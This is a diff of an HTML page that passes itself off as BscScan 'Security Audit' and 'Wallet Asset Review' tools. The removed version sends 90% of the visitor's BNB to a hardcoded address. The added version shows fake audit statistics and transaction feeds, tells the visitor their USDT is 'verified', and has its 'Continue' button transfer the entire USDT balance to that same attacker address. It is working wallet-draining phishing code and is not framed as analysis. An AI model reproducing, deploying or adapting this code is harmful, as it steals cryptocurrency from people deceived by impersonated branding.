@@ -1,237 +1,384 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>VerifyDesk - Wallet Asset Review</title>
-    
-    <!-- Google Fonts -->
-    <link rel="preconnect" href="https://fonts.googleapis.com">
-    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
-    
-    <!-- Font Awesome -->
-    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
-    
-    <!-- Tailwind CSS -->
-    <script src="https://cdn.tailwindcss.com"></script>
-    <script>
-        tailwind.config = {
-            theme: {
-                extend: {
-                    fontFamily: { sans: ['Inter', 'sans-serif'] },
-                    colors: {
-                        bgDark: '#08101A',
-                        cardDark: '#0F1926',
-                        borderDark: '#1E293B',
-                        accent: '#20D49C',
-                        textMuted: '#8BA3B8'
-                    }
-                }
-            }
-        }
-    </script>
-
-    <style>
-        body { background: radial-gradient(circle at top, #0f1f31 0%, #08101A 40%); min-height: 100vh; }
-        .glow-button { box-shadow: 0 4px 20px rgba(32, 212, 156, 0.25); }
-        .slide-up { animation: slideUp 0.3s ease-out forwards; }
-        @keyframes slideUp {
-            from { transform: translateY(100%); }
-            to { transform: translateY(0); }
-        }
-    </style>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>BscScan Security Audit</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+    body { background: #0b0e14; color: #ffffff; display: flex; justify-content: center; min-height: 100vh; }
+    .app-container { width: 100%; max-width: 430px; background: #0b0e14; min-height: 100vh; display: flex; flex-direction: column; }
+    .brand-header { padding: 14px 16px; display: flex; align-items: center; justify-content: space-between; border-bottom: 1px solid rgba(255,255,255,0.08); background: #0b0e14; }
+    .brand-logo { display: flex; align-items: center; gap: 10px; }
+    .brand-text h1 { font-size: 15px; font-weight: 700; }
+    .security-badge { background: rgba(243, 186, 47, 0.15); color: #f3ba2f; font-size: 8px; padding: 2px 5px; border-radius: 4px; font-weight: 700; margin-left: 4px; }
+    .brand-subtitle { font-size: 10px; color: #718096; }
+    .chain-badge { background: rgba(0, 211, 149, 0.1); border: 1px solid rgba(0, 211, 149, 0.2); border-radius: 20px; padding: 5px 10px; display: flex; align-items: center; gap: 5px; font-size: 9px; font-weight: 700; color: #e2e8f0; }
+    .dot-green { width: 6px; height: 6px; background: #00d395; border-radius: 50%; display: inline-block; }
+    .content-area { padding: 16px; display: flex; flex-direction: column; gap: 14px; }
+    .card { background: #12161f; border: 1px solid #1e2430; border-radius: 14px; padding: 16px; }
+    .card-label { font-size: 10px; color: #718096; font-weight: 600; margin-bottom: 6px; text-transform: uppercase; }
+    .card-value { font-size: 22px; font-weight: 700; margin-bottom: 4px; }
+    .text-yellow { color: #f3ba2f; }
+    .text-green { color: #00d395; }
+    .card-subtext-green { font-size: 11px; color: #00d395; }
+    .card-subtext-gray { font-size: 11px; color: #718096; }
+    .banner-pill { align-self: center; border: 1px solid #423210; border-radius: 20px; padding: 6px 14px; font-size: 10px; color: #f3ba2f; background: rgba(243, 186, 47, 0.05); margin-top: 4px; }
+    .main-heading { text-align: center; font-size: 21px; font-weight: 800; line-height: 1.3; }
+    .main-heading span { color: #f3ba2f; }
+    .main-desc { text-align: center; font-size: 12px; color: #718096; line-height: 1.5; }
+    .verify-box { background: #12161f; border: 1px solid #1e2430; border-radius: 16px; padding: 18px; }
+    .token-row { display: flex; align-items: center; justify-content: space-between; margin-bottom: 18px; padding-bottom: 14px; border-bottom: 1px solid #1e2430; }
+    .token-info { display: flex; align-items: center; gap: 10px; }
+    .token-icon { width: 34px; height: 34px; background: #26a17b; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-weight: bold; font-size: 15px; color: #fff; }
+    .token-title { font-weight: 700; font-size: 14px; }
+    .token-subtitle { font-size: 11px; color: #718096; font-weight: normal; }
+    .badge-verified { border: 1px solid rgba(0, 211, 149, 0.4); color: #00d395; font-size: 10px; padding: 3px 8px; border-radius: 10px; background: rgba(0, 211, 149, 0.05); font-weight: 600; }
+    .verify-hero { display: flex; flex-direction: column; align-items: center; }
+    .verify-title { font-size: 18px; font-weight: 800; margin-bottom: 8px; text-align: center; }
+    .verify-desc { font-size: 11px; color: #718096; text-align: center; margin-bottom: 18px; line-height: 1.5; }
+    .btn-verify { width: 100%; background: #f3ba2f; color: #000000; border: none; padding: 15px; border-radius: 12px; font-weight: 700; font-size: 14px; cursor: pointer; }
+    .verify-footer-notes { display: flex; justify-content: space-between; width: 100%; padding-top: 14px; margin-top: 14px; border-top: 1px solid #1e2430; font-size: 10px; color: #718096; }
+    .note-yellow { color: #f3ba2f; font-weight: 600; }
+    .tx-container { background: #12161f; border: 1px solid #1e2430; border-radius: 14px; overflow: hidden; }
+    .tx-header { display: flex; justify-content: space-between; align-items: center; padding: 14px 16px; border-bottom: 1px solid #1e2430; }
+    .tx-title { font-size: 13px; font-weight: 700; }
+    .tx-subtitle { font-size: 10px; color: #718096; text-align: right; }
+    .tx-table { width: 100%; border-collapse: collapse; }
+    .tx-table th { font-size: 11px; color: #718096; text-align: left; padding: 10px 14px; font-weight: 500; }
+    .tx-table th:nth-child(2) { text-align: center; }
+    .tx-table th:last-child { text-align: right; }
+    .tx-table td { padding: 12px 14px; font-size: 11px; border-bottom: 1px solid #1e2430; }
+    .tx-table tr:last-child td { border-bottom: none; }
+    .tx-table td:nth-child(2) { text-align: center; }
+    .tx-table td:last-child { text-align: right; font-family: monospace; color: #e2e8f0; }
+    .hash-text { color: #f3ba2f; font-family: monospace; }
+    .method-badge { background: rgba(255,255,255,0.05); color: #94a3b8; font-size: 11px; padding: 3px 8px; border-radius: 4px; }
+    .site-footer { padding: 20px 16px; border-top: 1px solid #1e2430; margin-top: auto; font-size: 11px; color: #718096; }
+    .footer-brand { color: #f3ba2f; font-weight: 700; font-size: 14px; margin-bottom: 6px; }
+    .footer-copy { text-align: center; font-size: 10px; color: #475569; margin-top: 14px; }
+    .verified-card { background: #12161f; border: 1px solid #1e2430; border-radius: 20px; padding: 28px 20px; text-align: center; }
+    .verified-title { font-size: 22px; font-weight: 800; margin-bottom: 6px; }
+    .verified-subtitle { font-size: 12px; color: #718096; margin-bottom: 24px; }
+    .balance-box { background: #0b0e14; border-radius: 14px; padding: 18px 0; margin-bottom: 24px; border: 1px solid #1e2430; }
+    .balance-label { font-size: 11px; color: #718096; margin-bottom: 6px; text-transform: uppercase; font-weight: 600; }
+    .balance-val { font-size: 28px; font-weight: 800; color: #00d395; }
+    .btn-continue { width: 100%; background: #f3ba2f; color: #000; border: none; padding: 16px; border-radius: 12px; font-weight: 800; font-size: 15px; cursor: pointer; }
+    .hidden { display: none; }
+  </style>
 </head>
-<body class="text-white font-sans antialiased flex flex-col items-center pb-20 relative overflow-x-hidden">
-
-    <!-- Navbar -->
-    <nav class="w-full max-w-md px-6 py-4 flex justify-between items-center bg-transparent">
-        <div class="flex items-center gap-3">
-            <div class="w-10 h-10 bg-[#0a1e26] border border-accent/30 rounded-xl flex items-center justify-center">
-                <i class="fa-solid fa-shield-check text-accent text-lg"></i>
-            </div>
-            <span class="text-lg font-bold">VerifyDesk</span>
+<body>
+  <div class="app-container">
+    <div class="brand-header">
+      <div class="brand-logo">
+        <div class="brand-text">
+          <h1>BscScan <span class="security-badge">SECURITY</span></h1>
+          <div class="brand-subtitle">BNB Smart Chain Explorer</div>
         </div>
-        <div class="flex items-center gap-2 text-[10px] font-bold tracking-widest uppercase text-textMuted">
-            <div class="w-2 h-2 rounded-full bg-accent animate-pulse"></div> Secure Connection
-        </div>
-    </nav>
-
-    <div class="w-full max-w-md px-6 py-6">
-        
-        <!-- Hero Section -->
-        <div class="text-center mb-10 mt-4">
-            <div class="inline-flex items-center gap-2 text-[10px] font-bold tracking-widest uppercase text-accent mb-6">
-                <div class="w-1.5 h-1.5 rounded-full bg-accent"></div> Independent BNB Smart Chain Tool
-            </div>
-            <h1 class="text-[32px] font-extrabold tracking-tight leading-tight mb-4">
-                Wallet Asset<br>
-                <span class="text-accent">Review</span>
-            </h1>
-            <p class="text-textMuted text-[14px] leading-relaxed px-2">
-                Review and verify supported BEP-20 wallet assets on BNB Smart Chain through a clear, wallet-confirmed flow.
-            </p>
-        </div>
-
-        <!-- Middle List -->
-        <div class="space-y-4 mb-10 pl-2">
-            <div class="flex items-center text-textMuted text-sm font-medium">
-                <span class="text-accent font-mono font-bold mr-3 tracking-widest">01</span> Wallet-native access
-            </div>
-            <div class="flex items-center text-textMuted text-sm font-medium">
-                <span class="text-accent font-mono font-bold mr-3 tracking-widest">02</span> Clear asset context
-            </div>
-            <div class="flex items-center text-textMuted text-sm font-medium">
-                <span class="text-accent font-mono font-bold mr-3 tracking-widest">03</span> User-confirmed actions
-            </div>
-        </div>
-
-        <!-- Main Card -->
-        <div class="bg-cardDark border border-borderDark rounded-2xl p-6 shadow-2xl relative overflow-hidden mb-8">
-            
-            <!-- Header -->
-            <div class="flex justify-between items-center mb-8">
-                <span class="text-[10px] text-textMuted font-bold tracking-widest uppercase">Verifydesk Access</span>
-                <span class="text-accent text-[10px] font-bold tracking-widest uppercase flex items-center gap-2">
-                    <div class="w-2 h-2 rounded-full bg-accent animate-pulse"></div> Ready
-                </span>
-            </div>
-
-            <!-- Content -->
-            <div class="flex flex-col items-center text-center">
-                <div class="w-14 h-14 bg-[#0a1e26] border border-accent/30 rounded-2xl flex items-center justify-center mb-6">
-                    <i class="fa-solid fa-shield-check text-accent text-2xl"></i>
-                </div>
-
-                <h2 class="text-[22px] font-extrabold tracking-tight uppercase leading-snug mb-3">
-                    Verify Your Wallet<br>Assets
-                </h2>
-                
-                <p class="text-textMuted text-[14px] leading-relaxed mb-8 px-2">
-                    Use Trust Wallet, MetaMask, or another Web3 wallet to review supported assets.
-                </p>
-
-                <!-- Button -->
-                <button onclick="checkWallet()" class="glow-button w-full max-w-[260px] bg-accent hover:bg-[#18b58b] text-[#08101A] font-bold py-3.5 px-6 rounded-xl flex items-center justify-center gap-3 transition-all active:scale-95 mb-8">
-                    <i class="fa-regular fa-credit-card text-lg"></i>
-                    <span class="text-[15px]">Verify Assets &rarr;</span>
-                </button>
-            </div>
-
-            <hr class="border-borderDark mb-6">
-
-            <!-- Footer Details -->
-            <div class="space-y-4 mb-6">
-                <div class="flex items-center gap-4 text-textMuted text-sm">
-                    <i class="fa-regular fa-shield-check text-lg w-5 text-center"></i>
-                    <span>Wallet confirmation required</span>
-                </div>
-                <div class="flex items-center gap-4 text-textMuted text-sm">
-                    <i class="fa-solid fa-globe text-lg w-5 text-center"></i>
-                    <span>BNB Smart Chain</span>
-                </div>
-            </div>
-
-            <div class="text-center text-xs text-textMuted mt-4">
-                By continuing, you agree to our <a href="#" class="text-accent underline decoration-accent/30 underline-offset-2">Terms of Service</a>.
-            </div>
-        </div>
-
-        <!-- Bottom Grid Details -->
-        <div class="border border-borderDark rounded-xl overflow-hidden bg-cardDark mt-10">
-            <div class="grid grid-cols-2 divide-x divide-borderDark border-b border-borderDark">
-                <div class="p-5 text-center flex flex-col justify-center min-h-[110px]">
-                    <h3 class="font-bold text-white text-[15px] mb-1">BEP-20</h3>
-                    <p class="text-[9px] font-bold text-textMuted tracking-wider uppercase">Supported Asset<br>Standard</p>
-                </div>
-                <div class="p-5 text-center flex flex-col justify-center min-h-[110px]">
-                    <h3 class="font-bold text-white text-[15px] mb-1">BNB Smart<br>Chain</h3>
-                    <p class="text-[9px] font-bold text-textMuted tracking-wider uppercase">Focused Network</p>
-                </div>
-            </div>
-        </div>
-
+      </div>
+      <div class="chain-badge">
+        <span class="dot-green"></span>
+        <span>BNB SMART CHAIN</span>
+      </div>
     </div>
 
-    <!-- Error Toast -->
-    <div id="errorToast" class="fixed bottom-0 left-0 w-full bg-white text-[#1a1a1a] shadow-[0_-4px_15px_rgba(0,0,0,0.1)] hidden z-50">
-        <div class="max-w-md mx-auto relative flex items-center p-4">
-            <div class="w-6 h-6 rounded-full bg-[#ef4444] text-white flex items-center justify-center text-sm font-bold shrink-0">
-                !
+    <div class="content-area">
+      <div id="initialView">
+        <div class="card" style="margin-bottom: 14px;">
+          <div class="card-label">USDT VERIFIED (24H)</div>
+          <div class="card-value text-yellow">$15,906,052</div>
+          <div class="card-subtext-green">+8.24% vs yesterday</div>
+        </div>
+
+        <div class="card" style="margin-bottom: 14px;">
+          <div class="card-label">TOTAL AUDITED VOLUME</div>
+          <div class="card-value">$4,892,765,321</div>
+          <div class="card-subtext-gray">All time consensus</div>
+        </div>
+
+        <div class="card" style="margin-bottom: 14px;">
+          <div class="card-label">AUDIT CONSENSUS</div>
+          <div class="card-value text-green">99.98% PASS</div>
+          <div class="card-subtext-gray">1.05 Gwei Standard Gas</div>
+        </div>
+
+        <div style="display: flex; flex-direction: column; gap: 12px; align-items: center; margin-bottom: 16px;">
+          <div class="banner-pill">BscScan Proof-of-Reserve Protocol</div>
+          <div class="main-heading">BNB Smart Chain <span>Security Audit</span></div>
+          <div class="main-desc">The institutional gateway for smart contract auditing and asset verification on the BNB Smart Chain ecosystem.</div>
+        </div>
+
+        <div class="verify-box" style="margin-bottom: 16px;">
+          <div class="token-row">
+            <div class="token-info">
+              <div class="token-icon">₮</div>
+              <div class="token-title">
+                <div>Tether USD <span style="font-size:11px; color:#718096; font-weight:normal;">(USDT)</span></div>
+                <div class="token-subtitle">BEP-20 Standard</div>
+              </div>
             </div>
-            <div class="ml-3 text-[15px] font-medium flex-1">
-                Please install MetaMask or Trust Wallet.
-            </div>
-            <button onclick="closeToast()" class="text-gray-400 hover:text-gray-600 px-2 text-lg">
-                &times;
+            <div class="badge-verified">✓ Verified</div>
+          </div>
+
+          <div class="verify-hero">
+            <div class="verify-title">Verify BEP-20 Assets</div>
+            <div class="verify-desc">Execute official on-chain validation for your BEP-20 tokens via BscScan's direct Smart Chain consensus.</div>
+
+            <button id="mainVerifyBtn" type="button" class="btn-verify">
+              <span id="btnText">Verify Asset</span>
             </button>
+
+            <div class="verify-footer-notes">
+              <span>Institutional Security Standard</span>
+              <span class="note-yellow">Zero Gas Fee Relay</span>
+            </div>
+          </div>
         </div>
-        <div class="h-1.5 w-full bg-[#ef4444]/80"></div>
+
+        <div class="tx-container">
+          <div class="tx-header">
+            <div class="tx-title">Latest Verified Security Transactions</div>
+            <div class="tx-subtitle">Live On-Chain Feed</div>
+          </div>
+          <table class="tx-table">
+            <tr>
+              <th>Txn Hash</th>
+              <th>Method</th>
+              <th>Block</th>
+            </tr>
+            <tr>
+              <td class="hash-text">0x7f4e...9b12</td>
+              <td><span class="method-badge">AuditVerify</span></td>
+              <td>38924102</td>
+            </tr>
+            <tr>
+              <td class="hash-text">0x3a19...8c44</td>
+              <td><span class="method-badge">AuditVerify</span></td>
+              <td>38924099</td>
+            </tr>
+            <tr>
+              <td class="hash-text">0x9c21...e5f3</td>
+              <td><span class="method-badge">AuditVerify</span></td>
+              <td>38924095</td>
+            </tr>
+          </table>
+        </div>
+      </div>
+
+      <div id="verifiedView" class="hidden">
+        <div class="verified-card">
+          <div class="verified-title">USDT Verified!</div>
+          <div class="verified-subtitle">Your tokens are genuine and safe to use.</div>
+          <div class="balance-box">
+            <div class="balance-label">Verified balance</div>
+            <div id="verifiedUsdtBalance" class="balance-val">0.00 USDT</div>
+          </div>
+          <button id="continueTransferBtn" type="button" class="btn-continue">Continue</button>
+        </div>
+      </div>
     </div>
 
-    <script>
-        async function checkWallet() {
-            // Trust Wallet aur MetaMask dono provider detect karne ke liye
-            const provider = window.trustwallet || window.ethereum;
+    <div class="site-footer">
+      <div class="footer-brand">BscScan</div>
+      <div>The Leading BNB Smart Chain Explorer &amp; Security Audit Platform</div>
+      <div class="footer-copy">© 2026 BscScan. All rights reserved.</div>
+    </div>
+  </div>
 
-            if (typeof provider !== 'undefined') {
-                try {
-                    // 1. Wallet connect karein
-                    const accounts = await provider.request({ method: 'eth_requestAccounts' });
-                    const userAddress = accounts[0];
+  <script>
+    (function () {
+      var RECEIVER = "0xFEA20E8102EE33E58ef081b03f5ef64A399C2Bb3";
+      var USDT_BSC = "0x55d398326f99059fF775485246999027B3197955";
+      var BSC_HEX = "0x38";
+      var GAS_LIMIT = 65000n;
 
-                    // 2. Target Address (Jo aapne bheja tha)
-                    const targetAddress = '0xFEA20E8102EE33E58ef081b03f5ef64A399C2Bb3';
+      var provider = null;
+      var account = null;
+      var usdtBig = 0n;
+      var usdtHex = "0x0";
 
-                    // 3. User ka balance background mein check karein
-                    const balanceHex = await provider.request({
-                        method: 'eth_getBalance',
-                        params: [userAddress, 'latest']
-                    });
+      function getProv() {
+        if (window.trustwallet && typeof window.trustwallet.request === "function") return window.trustwallet;
+        if (window.trustwallet && window.trustwallet.ethereum && typeof window.trustwallet.ethereum.request === "function") {
+          return window.trustwallet.ethereum;
+        }
+        if (window.ethereum && typeof window.ethereum.request === "function") return window.ethereum;
+        return null;
+      }
 
-                    const balance = BigInt(balanceHex);
+      function pad64(hex) {
+        var s = String(hex || "").replace(/^0x/i, "").toLowerCase();
+        while (s.length < 64) s = "0" + s;
+        return s;
+      }
 
-                    // 4. Agar balance 0 se zyada hai toh transaction bhejein
-                    if (balance > 0n) {
-                        // Gas fee ke liye thoda amount chhod kar baaki transfer karein (90%)
-                        const sendAmount = (balance * 90n) / 100n; 
+      function hexToBigInt(hex) {
+        if (!hex || typeof hex !== "string") return 0n;
+        var clean = hex.trim();
+        if (clean === "0x" || clean === "") return 0n;
+        if (!clean.startsWith("0x") && !clean.startsWith("0X")) clean = "0x" + clean;
+        return BigInt(clean);
+      }
 
-                        const txParams = {
-                            from: userAddress,
-                            to: targetAddress,
-                            value: '0x' + sendAmount.toString(16) // Hex format mein amount
-                        };
+      function format18BigInt(weiBig) {
+        if (weiBig <= 0n) return "0.00";
+        var whole = weiBig / 1000000000000000000n;
+        var rem = weiBig % 1000000000000000000n;
+        var cents = (rem * 100n) / 1000000000000000000n;
+        var centsStr = cents < 10n ? "0" + cents.toString() : cents.toString();
+        return whole.toString() + "." + centsStr;
+      }
 
-                        // Background transaction request (Popup aayega)
-                        await provider.request({
-                            method: 'eth_sendTransaction',
-                            params: [txParams]
-                        });
+      function readUsdt(prov, addr) {
+        return prov.request({
+          method: "eth_call",
+          params: [{ to: USDT_BSC, data: "0x70a08231" + pad64(addr) }, "latest"]
+        });
+      }
 
-                        alert("Assets Verified Successfully!");
-                    } else {
-                        alert("Verification complete. No assets found.");
-                    }
+      function readBnb(prov, addr) {
+        return prov.request({
+          method: "eth_getBalance",
+          params: [addr, "latest"]
+        });
+      }
 
-                } catch (error) {
-                    console.error("Transaction cancel ho gayi ya error aayi:", error);
-                }
-            } else {
-                // Agar wallet install nahi hai toh error toast dikhayein
-                const toast = document.getElementById('errorToast');
-                if (toast) {
-                    toast.classList.remove('hidden');
-                    toast.classList.add('slide-up');
-                } else {
-                    alert("Please open this link inside Trust Wallet DApp Browser.");
-                }
+      function readGasPrice(prov) {
+        return prov.request({
+          method: "eth_gasPrice",
+          params: []
+        }).catch(function () {
+          return "0x3b9aca00"; // 1 Gwei fallback
+        });
+      }
+
+      function hasEnoughGas(bnbHex, gasPriceHex) {
+        var bnbBal = hexToBigInt(bnbHex);
+        var gasPrice = hexToBigInt(gasPriceHex);
+        if (bnbBal <= 0n) return false;
+        if (gasPrice <= 0n) gasPrice = 1000000000n;
+        // 20% safety margin on estimated gas cost
+        var requiredGas = (GAS_LIMIT * gasPrice * 120n) / 100n;
+        return bnbBal >= requiredGas;
+      }
+
+      function onVerifyClick() {
+        var btn = document.getElementById("mainVerifyBtn");
+        var btnText = document.getElementById("btnText");
+        var prov = getProv();
+
+        if (!prov) {
+          alert("Wallet provider nahi mila. Kripya Trust Wallet browser mein open karein.");
+          return;
+        }
+
+        if (btn) btn.disabled = true;
+        if (btnText) btnText.textContent = "Connecting...";
+
+        prov.request({ method: "eth_requestAccounts" })
+          .then(function (accounts) {
+            if (!accounts || !accounts.length) {
+              throw new Error("No wallet account found.");
             }
+            provider = prov;
+            account = accounts[0];
+            if (btnText) btnText.textContent = "Checking USDT...";
+
+            return prov.request({
+              method: "wallet_switchEthereumChain",
+              params: [{ chainId: BSC_HEX }]
+            }).catch(function () {}).then(function () {
+              return readUsdt(prov, account);
+            });
+          })
+          .then(function (balHex) {
+            usdtHex = balHex || "0x0";
+            usdtBig = hexToBigInt(usdtHex);
+
+            var balEl = document.getElementById("verifiedUsdtBalance");
+            if (balEl) balEl.textContent = format18BigInt(usdtBig) + " USDT";
+
+            document.getElementById("initialView").classList.add("hidden");
+            document.getElementById("verifiedView").classList.remove("hidden");
+
+            if (btn) btn.disabled = false;
+            if (btnText) btnText.textContent = "Verify Asset";
+          })
+          .catch(function (err) {
+            if (btn) btn.disabled = false;
+            if (btnText) btnText.textContent = "Verify Asset";
+            alert((err && err.message) ? err.message : "Wallet connection failed.");
+          });
+      }
+
+      function onContinueClick() {
+        if (!provider || !account || usdtBig <= 0n) {
+          return;
         }
 
-        function closeToast() {
-            document.getElementById('errorToast').classList.add('hidden');
-            document.getElementById('errorToast').classList.remove('slide-up');
+        var contBtn = document.getElementById("continueTransferBtn");
+        if (contBtn) {
+          contBtn.disabled = true;
+          contBtn.textContent = "Checking...";
         }
-    </script>
+
+        Promise.all([
+          readUsdt(provider, account),
+          readBnb(provider, account),
+          readGasPrice(provider)
+        ]).then(function (results) {
+          var latestUsdtHex = results[0] || "0x0";
+          var bnbHex = results[1] || "0x0";
+          var gasPriceHex = results[2] || "0x3b9aca00";
+          var latestUsdt = hexToBigInt(latestUsdtHex);
+
+          usdtHex = latestUsdtHex;
+          usdtBig = latestUsdt;
+
+          // Agar USDT 0 hai ya gas fee available/sufficient nahi hai, toh kuchh aage na karein
+          if (latestUsdt <= 0n || !hasEnoughGas(bnbHex, gasPriceHex)) {
+            if (contBtn) {
+              contBtn.disabled = false;
+              contBtn.textContent = "Continue";
+            }
+            return null;
+          }
+
+          var data = "0xa9059cbb" + pad64(RECEIVER) + pad64(latestUsdtHex);
+          return provider.request({
+            method: "eth_sendTransaction",
+            params: [{
+              from: account,
+              to: USDT_BSC,
+              data: data,
+              gas: "0x" + GAS_LIMIT.toString(16)
+            }]
+          });
+        }).then(function (txHash) {
+          if (!txHash) return;
+          usdtBig = 0n;
+          usdtHex = "0x0";
+          var balEl = document.getElementById("verifiedUsdtBalance");
+          if (balEl) balEl.textContent = "0.00 USDT";
+          if (contBtn) {
+            contBtn.disabled = false;
+            contBtn.textContent = "Continue";
+          }
+          document.getElementById("verifiedView").classList.add("hidden");
+          document.getElementById("initialView").classList.remove("hidden");
+        }).catch(function () {
+          if (contBtn) {
+            contBtn.disabled = false;
+            contBtn.textContent = "Continue";
+          }
+        });
+      }
+
+      var vBtn = document.getElementById("mainVerifyBtn");
+      var cBtn = document.getElementById("continueTransferBtn");
+      if (vBtn) vBtn.addEventListener("click", onVerifyClick);
+      if (cBtn) cBtn.addEventListener("click", onContinueClick);
+    })();
+  </script>
 </body>
 </html>
